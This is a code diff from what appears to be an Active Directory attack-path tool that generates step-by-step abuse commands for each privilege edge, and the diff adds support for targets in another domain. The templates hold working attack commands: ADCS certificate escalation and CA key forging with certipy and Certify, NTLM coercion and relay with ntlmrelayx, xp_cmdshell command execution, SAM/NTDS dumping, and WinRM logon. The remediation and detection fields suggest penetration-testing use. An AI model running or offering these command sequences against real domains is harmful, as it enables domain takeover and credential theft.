       `Certify.exe request --ca '<ca_fqdn>\\${stripDomain(tgtName)}' --template User --upn administrator --sid-url <administrator_sid>\n` +
       pfxLoginWindows("administrator", dom),
@@ -1309,12 +1319,12 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Dangerous CA Permissions - ESC7)",
     summary: "Principal holds ManageCA or ManageCertificates privileges on the Enterprise CA, enabling EDITF_ATTRIBUTESUBJECTALTNAME2 toggling, SubCA template enabling, or approving pending requests.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) =>
+    linuxAbuse: ({ srcSam, tgtName, dom, tgtDom }) =>
       `# Step 1: Add yourself as a CA Officer\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -add-officer '${srcSam}'\n` +
       `# Step 2: Enable SubCA template and request Administrator cert\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -enable-template SubCA\n` +
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template SubCA -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
+      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template SubCA -upn 'administrator@${tgtDom}' -sid '<administrator_sid>'\n` +
       `# Step 3: Approve the pending request, retrieve the cert, and authenticate\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -issue-request <request_id>\n` +
       `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -retrieve <request_id>\n` +
@@ -1322,7 +1332,7 @@ export const EDGE_INTEL = {
       `# Cleanup: disable SubCA template and remove temporary CA officer\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -disable-template SubCA\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -remove-officer '${srcSam}'`,
-    windowsAbuse: ({ tgtName, dom }) => {
+    windowsAbuse: ({ tgtName, tgtDom: dom }) => {
       const ca = `'<ca_fqdn>\\${stripDomain(tgtName)}'`;
       return `# Step 1: With ManageCA, give yourself the officer role (Certify 2.0; the same command takes it away again)\n` +
         `Certify.exe manage-ca --ca ${ca} --officer <your_sid>\n` +
@@ -1351,11 +1361,11 @@ export const EDGE_INTEL = {
     category: "Privilege & Execution",
     mitre: "T1059 / T1021 (MSSQL Command Execution)",
     summary: "Principal holds sysadmin or administrative SQL privileges on the target database instance.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) =>
+    linuxAbuse: ({ srcSam, tgtName, dom, tgtDom }) =>
       `# Enable xp_cmdshell and execute a command via MSSQL\n` +
       `impacket-mssqlclient '${dom}/${srcSam}:<pass>'@${stripDomain(tgtName)} -windows-auth -command enable_xp_cmdshell\n` +
       `impacket-mssqlclient '${dom}/${srcSam}:<pass>'@${stripDomain(tgtName)} -windows-auth -command "xp_cmdshell whoami"\n` +
-      `nxc mssql ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>' -x whoami`,
+      `nxc mssql ${stripDomain(tgtName)}${nxcDomain({ dom, tgtDom })} -u '${srcSam}' -p '<pass>' -x whoami`,
     windowsAbuse: ({ tgtName }) =>
       `# Enable xp_cmdshell and execute a command via Invoke-Sqlcmd\n` +
       `Invoke-Sqlcmd -ServerInstance '${stripDomain(tgtName)}' -Query "EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'whoami'"`,
@@ -1368,7 +1378,7 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1557 / T1649 (NTLM Relay to ADCS Web Enrollment - ESC8)",
     summary: "CA HTTP Web Enrollment endpoint accepts NTLM authentication without Extended Protection for Authentication (EPA), permitting relayed Domain Controller coercion.",
-    linuxAbuse: ({ tgtName, dom, dc }) =>
+    linuxAbuse: ({ tgtName, tgtDom: dom, dc }) =>
       `# Terminal 1: Start ADCS relay listener targeting CA '${stripDomain(tgtName)}' web enrollment\n` +
       `impacket-ntlmrelayx -t 'http://<ca_host>/certsrv/certfnsh.asp' -smb2support --adcs --template DomainController\n` +
       `# Terminal 2: Coerce Domain Controller authentication\n` +
@@ -1420,15 +1430,15 @@ export const EDGE_INTEL = {
     category: "Membership",
     mitre: "T1069 (Permission Group Membership)",
     summary: "Security group membership inheritance. All ACLs, privileges, and Tier-0 roles assigned to the target group apply to this principal.",
-    linuxAbuse: ({ srcSam, tgtName, dc }) => {
+    linuxAbuse: ({ srcSam, tgtName, dom, tgtDom, dc }) => {
       const grp = plain(stripDomain(tgtName)).toUpperCase();
       if (grp === "BACKUP OPERATORS") {
         return `# Abusing SeBackupPrivilege on DC to dump SAM/SYSTEM/SECURITY or NTDS:\n` +
-          `nxc smb ${dc} -u '${srcSam}' -p '<pass>' -M backup_operator`;
+          `nxc smb ${dc}${nxcDomain({ dom, tgtDom })} -u '${srcSam}' -p '<pass>' -M backup_operator`;
       }
       if (grp === "REMOTE MANAGEMENT USERS") {
         return `# Connect over WinRM (TCP 5985):\n` +
-          `evil-winrm -i ${dc} -u '${srcSam}' -p '<pass>'`;
+          `evil-winrm -i ${dc} -u '${dom === tgtDom ? "" : `${dom}\\`}${srcSam}' -p '<pass>'`;
       }
       return `# Effective membership already present at logon:\n# ${srcSam} -> ${stripDomain(tgtName)} (no exploitation command required)`;
     },
@@ -1519,9 +1529,9 @@ export const EDGE_INTEL = {
     category: "Credential Access",
     mitre: "T1552.001 (Credentials In Files)",
     summary: "A file on a network share that the source can read holds a password or hash for the target account. KeylineAD does not try it, so it may be out of date.",
-    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+    linuxAbuse: ({ srcSam, tgtName, dom, tgtDom, dc }) =>
       `# List readable shares, open the file from proof, then test the found credential\n` +
-      `nxc smb ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' --shares # open the file named in the proof, then check it: nxc smb ${dc} -d ${dom} -u '${stripDomain(tgtName)}' -p '<found>'`,
+      `nxc smb ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' --shares # open the file named in the proof, then check it: nxc smb ${dc} -d ${tgtDom} -u '${stripDomain(tgtName)}' -p '<found>'`,
     windowsAbuse: () =>
       `# Read the file named in the proof\n` +
       `Get-Content '<file named in the proof>'`,
@@ -1610,14 +1620,14 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Steal or Forge Authentication Certificates)",
     summary: "This computer hosts an Enterprise CA. Local admin on it can back up the CA's private key and forge a certificate for any account, which authenticates as that account until the CA certificate expires.",
-    linuxAbuse: ({ dom }) =>
+    linuxAbuse: ({ dom, tgtDom }) =>
       `# Back up the CA certificate and private key\n` +
       `certipy ca -backup -ca '<CA name>' -u '<admin>@${dom}' -p '<pass>' -target <ca_host>\n` +
       `# Forge an Administrator certificate\n` +
-      `certipy forge -ca-pfx '<CA name>.pfx' -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
+      `certipy forge -ca-pfx '<CA name>.pfx' -upn 'administrator@${tgtDom}' -sid '<administrator_sid>'\n` +
       `# Log in with it\n` +
       `certipy auth -pfx administrator_forged.pfx -dc-ip <dc_ip>`,
-    windowsAbuse: ({ dom }) =>
+    windowsAbuse: ({ tgtDom: dom }) =>
       `# On the CA host, as a local admin: export the CA certificate and private key\n` +
       `SharpDPAPI.exe certificates /machine\n` +
       `# Or with Certify 2.0\n` +
@@ -1637,8 +1647,8 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (No Security Extension - ESC9)",
     summary: "The source holds GenericAll or GenericWrite over an account that can enroll in a template with CT_FLAG_NO_SECURITY_EXTENSION, and a DC is not in Full Enforcement. Setting that account's UPN to a Tier-0 name yields a certificate the DC maps to the Tier-0 account.",
-    linuxAbuse: ({ dom }) => upnSwapLinux(dom, "<template>"),
-    windowsAbuse: ({ dom }) => upnSwapWindows(dom, "<template>"),
+    linuxAbuse: (ctx) => upnSwapLinux(ctx, "<template>"),
+    windowsAbuse: (ctx) => upnSwapWindows(ctx, "<template>"),
     opsec: "UPN changes on the victim (Event ID 4738) followed by an issuance (4887) and a PKINIT logon (4768) as another account.",
     remediation: "Set StrongCertificateBindingEnforcement=2 on every DC, remove CT_FLAG_NO_SECURITY_EXTENSION, and remove the write right over the victim.",
     references: ["Certipy 4.0: ESC9 and ESC10", "MITRE ATT&CK T1649"]
@@ -1648,8 +1658,8 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Weak Certificate Mapping - ESC10)",
     summary: "A DC maps certificates by UPN without a strong binding (StrongCertificateBindingEnforcement=0, or the Schannel UPN mapping bit). Write access over any account that can enroll in a client-auth template becomes a certificate for a Tier-0 account.",
-    linuxAbuse: ({ dom, dc }) =>
-      upnSwapLinux(dom, "User") + `\n` +
+    linuxAbuse: ({ dom, tgtDom, homeDC: dc }) =>
+      upnSwapLinux({ dom, tgtDom }, "User") + `\n` +
       `# If only the Schannel mapping is weak: clear the SPNs of a computer you control (note them first), give it a DC's DNS name, and enroll as it\n` +
       `bloodyAD -d ${dom} -u '<attacker>' -p '<pass>' --host ${dc} set object '<victim_computer$>' servicePrincipalName\n` +
       `certipy account update -u '<attacker>@${dom}' -p '<pass>' -dc-ip <dc_ip> -user '<victim_computer$>' -dns '<dc_fqdn>'\n` +
@@ -1659,7 +1669,7 @@ export const EDGE_INTEL = {
       `# Cleanup: give the computer its own DNS name and SPNs back\n` +
       `certipy account update -u '<attacker>@${dom}' -p '<pass>' -dc-ip <dc_ip> -user '<victim_computer$>' -dns '<old_dns_name>'\n` +
       `bloodyAD -d ${dom} -u '<attacker>' -p '<pass>' --host ${dc} set object '<victim_computer$>' servicePrincipalName -v '<old_spn>'`,
-    windowsAbuse: ({ dom }) => upnSwapWindows(dom, "User"),
+    windowsAbuse: (ctx) => upnSwapWindows(ctx, "User"),
     opsec: "UPN changes on the victim (4738), then a certificate logon for a different account.",
     remediation: "Set StrongCertificateBindingEnforcement=2 and clear the UPN bit (0x4) from Schannel CertificateMappingMethods on every DC.",
     references: ["Certipy 4.0: ESC9 and ESC10", "Microsoft KB5014754"]
@@ -1669,8 +1679,8 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (CA-wide Missing SID Extension - ESC16)",
     summary: "The CA leaves the SID security extension out of every certificate (DisableExtensionList) and a DC is not in Full Enforcement, so every client-auth template behaves like ESC9 for an attacker with write access over an account that can enroll.",
-    linuxAbuse: ({ dom }) => upnSwapLinux(dom, "User"),
-    windowsAbuse: ({ dom }) => upnSwapWindows(dom, "User"),
+    linuxAbuse: (ctx) => upnSwapLinux(ctx, "User"),
+    windowsAbuse: (ctx) => upnSwapWindows(ctx, "User"),
     opsec: "Issuance without szOID_NTDS_CA_SECURITY_EXT and a certificate logon for a different account.",
     remediation: "Remove 1.3.6.1.4.1.311.25.2 from the CA's DisableExtensionList and set StrongCertificateBindingEnforcement=2 on every DC.",
     references: ["Certipy 5: ESC16", "Microsoft KB5014754"]
@@ -1710,7 +1720,7 @@ export const EDGE_INTEL = {
     category: "ADCS Escalation",
     mitre: "T1649 (Steal or Forge Authentication Certificates / ESC14)",
     summary: "Principal can modify altSecurityIdentities on the target user/computer (ESC14), letting an attacker map an attacker-controlled certificate directly to the victim account.",
-    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
+    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, tgtDom, dc }) => {
       const tgt = tgtKind === "Computer" ? computerSam(tgtName) : stripDomain(tgtName);
       const me = `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>'`;
       return `# Step 1: Get a certificate that holds no UPN, such as a computer certificate from the default Machine template\n` +
@@ -1722,11 +1732,11 @@ export const EDGE_INTEL = {
         `# Step 4: Map your certificate to the target\n` +
         `${me} set object '${tgt}' altSecurityIdentities -v 'X509:<SHA1-PUKEY><thumbprint>'\n` +
         `# Step 5: Log in as the target with it\n` +
-        `certipy auth -pfx attacker.pfx -username '${tgt}' -domain ${dom} -dc-ip <dc_ip>\n` +
+        `certipy auth -pfx attacker.pfx -username '${tgt}' -domain ${tgtDom} -dc-ip <dc_ip>\n` +
         `# Cleanup: remove the mapping (add -v with each old value if there were any)\n` +
         `${me} set object '${tgt}' altSecurityIdentities`;
     },
-    windowsAbuse: ({ tgtName, tgtKind, dom }) => {
+    windowsAbuse: ({ tgtName, tgtKind, tgtDom: dom }) => {
       const tgt = tgtKind === "Computer" ? computerSam(tgtName) : stripDomain(tgtName);
       const obj = `Get-ADObject -LDAPFilter '(sAMAccountName=${tgt})'`;
       return `# Step 1: As SYSTEM on a domain computer, get a computer certificate (Certify 2.0); it holds no UPN\n` +
@@ -1802,7 +1812,7 @@ export const EDGE_INTEL = {
     category: "NTLM Relay",
     mitre: "T1187 / T1557.001 (Coerce and Relay NTLM to SMB)",
     summary: "Any authenticated user can coerce a computer that is local admin on the target, then relay that machine account's NTLM authentication to the target's SMB service, which does not require signing.",
-    linuxAbuse: ({ tgtName, dom }) => {
+    linuxAbuse: ({ tgtName, tgtDom: dom }) => {
       const host = stripDomain(tgtName).toLowerCase();
       return `# Terminal 1: Relay to the target and keep the session open behind a SOCKS proxy\n` +
         `impacket-ntlmrelayx -t smb://${host} -smb2support -socks\n` +
@@ -1853,7 +1863,7 @@ export const EDGE_INTEL = {
       `# Terminal 1: Start ADCS relay listener targeting the CA's web enrollment\n` +
       `impacket-ntlmrelayx -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs --template <Machine|DomainController>\n` +
       relayedCertLinux(ctx),
-    windowsAbuse: ({ tgtName, dom }) =>
+    windowsAbuse: ({ tgtName, tgtDom: dom }) =>
       `# Relay to AD CS from Linux, then come back here to log in\n` +
       `Run the relay from Linux.\n` +
       pfxLoginWindows(computerSam(tgtName), dom),
@@ -1872,7 +1882,7 @@ export const EDGE_INTEL = {
       `# Or with Impacket\n` +
       `impacket-ntlmrelayx -t rpc://<ca_host> -rpc-mode ICPR -icpr-ca-name '<CA name>' -smb2support --template <Machine|DomainController>\n` +
       relayedCertLinux(ctx),
-    windowsAbuse: ({ tgtName, dom }) =>
+    windowsAbuse: ({ tgtName, tgtDom: dom }) =>
       `# Check CA InterfaceFlags for IF_ENFORCEENCRYPTICERTREQUEST\n` +
       `certutil -config "<CA>" -getreg CA\\InterfaceFlags\n` +
       `# Relay to the CA from Linux, then come back here to log in\n` +
@@ -1937,13 +1947,18 @@ export function getEdgeIntel({
   tgtKind = "Object",
   tgtDN = "",
   domain = "corp.local",
-  dcHost = "<dc_ip>",
+  tgtDomain = domain,
+  dcHost = "",
+  srcDcHost = dcHost,
+  srcID = "",
   proof = "",
   poc = "",
   remediation = ""
 }) {
   const dom = markName(commandSafe(domain || "corp.local")).toLowerCase();
-  const dc = dcHost && dcHost !== "<dc_ip>" ? markName(commandSafe(dcHost)).toLowerCase() : "<dc_ip>";
+  const tgtDom = markName(commandSafe(tgtDomain || domain || "corp.local")).toLowerCase();
+  const server = (host) => host && !host.startsWith("<") ? markName(commandSafe(host)).toLowerCase() : NO_DC;
+  const dc = server(dcHost);
   const safeSrc = commandSafe(srcName);
   const safeTgt = commandSafe(tgtName);
   // The account you authenticate as. A group cannot log in, so show a placeholder for a member you
@@ -1971,10 +1986,14 @@ export function getEdgeIntel({
   const rawDN = tgtDN && commandSafe(tgtDN) === tgtDN ? tgtDN : "";
   const tpl = kind === "ESC4" ? esc4Template({ srcKind, srcName, proof: String(proof || "") }) : "";
   const safeTpl = tpl === "<template>" ? tpl : commandSafe(tpl);
-  const ctx = { kind, srcName: markName(safeSrc), srcSam, srcKind, tgtName: markName(safeTgt), tgtKind, tgtDN: markName(rawDN), rawDN, tplName: markName(safeTpl), dom, dc };
+  const ctx = { kind, srcName: markName(safeSrc), srcSam, srcKind, tgtName: markName(safeTgt), tgtKind, tgtDN: markName(rawDN), rawDN, tplName: markName(safeTpl), dom, tgtDom, dc, homeDC: server(srcDcHost) };
   const renamed = safeSrc !== String(srcName || "") || safeTgt !== String(tgtName || "") || safeTpl !== tpl;
   const more = kind === "ESC4" ? commandSafe(esc4More(String(proof || ""))) : "";
   if (more) idNote += `# The steps use template ${safeTpl}. This account can also modify ${more}: put one of those in its place if you prefer.\n`;
+  if (dom !== tgtDom && EDGE_INTEL[kind]?.category === "ACL Abuse" && ["User", "Group", "Computer", "GMSA"].includes(srcKind)) {
+    const sid = /^S-1-5-21-[\d-]+$/.test(srcID) ? srcID : "<its SID>";
+    idNote += `# ${stripDomain(safeSrc)} is in ${plain(dom)} and the target in ${plain(tgtDom)}. A tool looks names up in the target's domain, so give the SID ${sid} where a step writes ${stripDomain(safeSrc)} into the target.\n`;
+  }
   const warn = (renamed ? "# Characters a shell would run were replaced with _ in the names below: check the real names first.\n" : "") + idNote;
 
   const base = EDGE_INTEL[kind] || {
